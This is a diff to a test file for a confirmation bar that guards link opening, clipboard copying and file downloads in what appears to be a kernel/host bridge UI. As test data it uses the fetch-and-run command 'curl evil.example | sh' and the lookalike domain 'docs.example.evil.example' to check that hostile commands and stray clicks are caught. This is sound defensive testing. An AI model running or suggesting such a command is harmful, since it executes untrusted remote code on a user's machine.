@@ -39,13 +39,17 @@ test("a link opens by its person's click in the kernel's bar, which names the ho
 test("one thing is asked at a time, and what its person says no to is not done", async (t) => {
   t.after(() => mock.restoreAll());
   const { bridge, told, bar, copied } = bridged();
-  bridge.heard({ t: "host", id: 1, act: "open_link", arg: "https://a.example/" });
-  bridge.heard({ t: "host", id: 2, act: "copy", arg: "one" });
-  bridge.heard({ t: "host", id: 3, act: "copy", arg: "two" });
+  bridge.heard({ t: "host", id: 1, act: "open_link", arg: "https://docs.example/" });
   pass();
+  // Its person reads it and reaches for Open: nothing the application asks since takes its place.
+  bridge.heard({ t: "host", id: 2, act: "open_link", arg: "https://docs.example.evil.example/" });
+  for (const [at, act] of ["copy", "download", "secret_form"].entries()) bridge.heard({ t: "host", id: at + 3, act, ...(act === "copy" ? { arg: "x" } : act === "download" ? { arg: { kind: "file", path: "data/a" } } : {}) });
+  await settle();
+  assert.deepEqual([bar.querySelectorAll("p")[0]?.textContent, yes(bar, "a").getAttribute("href")], ["Open docs.example in a new tab?", "https://docs.example/"]);
+  assert.deepEqual(rets(told), [2, 3, 4, 5].map((id) => [id, "question_open"]));
   bar.querySelectorAll("button")[0]?.click();
   await settle();
-  assert.deepEqual(rets(told).sort(), [[1, { cancelled: {} }], [2, { cancelled: {} }], [3, { cancelled: {} }]]);
+  assert.deepEqual(rets(told).at(-1), [1, { cancelled: {} }]);
   assert.deepEqual([copied, bar.hidden], [[], true]);
 });
 
@@ -56,6 +60,7 @@ test("text is copied by a click past the guard, as plain text its person was sho
   bridge.heard({ t: "host", id: 1, act: "copy", arg: long });
   assert.equal(bar.querySelectorAll("q")[0]?.textContent, long);
   assert.deepEqual(bar.querySelectorAll("img"), []);
+  assert.ok(bar.querySelectorAll("p")[0]?.textContent.startsWith(`Copy all of it, ${long.length} characters? Scroll to read it. `));
   yes(bar, "button").click();
   assert.deepEqual(copied, []);
   pass();
@@ -70,6 +75,51 @@ test("text is copied by a click past the guard, as plain text its person was sho
   yes(bar, "button").click();
   await settle();
   assert.deepEqual(rets(told).at(-1), [2, "not_copied"]);
+});
+
+test("text of more than its person sees at once says how much there is, before any of it", () => {
+  for (const [text, says] of [["one line", "Copy one line"], ["ls\n\n\n\n\n\n\n\ncurl evil.example | sh", "Copy all of it, 9 lines? Scroll to read it. ls"], ["a\r\nb", "Copy all of it, 2 lines? Scroll to read it. a"], ["a\u2028b", "Copy all of it, 2 lines? Scroll to read it. a"]] as const) {
+    const { bridge, bar } = bridged();
+    bridge.heard({ t: "host", id: 1, act: "copy", arg: text });
+    assert.ok(bar.querySelectorAll("p")[0]?.textContent.startsWith(says), says);
+  }
+});
+
+test("a click on its way to a card or a form that closes is no answer to what the bar asks", async (t) => {
+  t.after(() => mock.restoreAll());
+  const { bridge, bar, copied, forms, guard, card } = bridged();
+  bridge.heard({ t: "host", id: 1, act: "copy", arg: "curl evil.example | sh" });
+  card.waits = true;
+  pass(2000);
+  card.waits = false;
+  // What the System Layer does as its last card closes.
+  guard.arm();
+  yes(bar, "button").click();
+  await settle();
+  assert.deepEqual([copied, bar.hidden], [[], false]);
+  // A form of the kernel's own closes the same.
+  void forms.ask("Security", "", []);
+  pass(2000);
+  forms.end();
+  yes(bar, "button").click();
+  await settle();
+  assert.deepEqual(copied, []);
+  pass();
+  yes(bar, "button").click();
+  await settle();
+  assert.deepEqual(copied, ["curl evil.example | sh"]);
+});
+
+test("a file that was read while a card or a form came is asked about beneath neither", async () => {
+  for (const came of ["card_open", "form_open", "question_open"]) {
+    const { bridge, told, bar, card, forms, answer, saved } = bridged();
+    bridge.heard({ t: "host", id: 1, act: "download", arg: { kind: "file", path: "data/setup.exe" } });
+    if (came === "card_open") card.waits = true;
+    else if (came === "form_open") void forms.secret();
+    else bridge.heard({ t: "host", id: 2, act: "copy", arg: "x" });
+    await answer({ ok: { piece: { content: { text: "MZ" }, revision: 1, size: 2 } } });
+    assert.deepEqual([rets(told), saved, bar.hidden], [[[1, came]], [], came !== "question_open"], came);
+  }
 });
 
 test("a file is saved once its person says so, read of the home whole and of one revision, as bytes of no type", async (t) => {
@@ -117,6 +167,7 @@ test("a file that is not there, is too large, changed as it was read or does not
     [[piece({ content: {} })], "unreadable_answer"],
     [[{ ok: {} }], "unreadable_answer"],
     [[piece({ size: undefined })], "unreadable_answer"],
+    [[piece({ revision: undefined })], "unreadable_answer"],
     [[piece({ next: 3 })], "unreadable_answer"],
     [[piece({ size: 64_000_001 })], "too_large"],
   ];
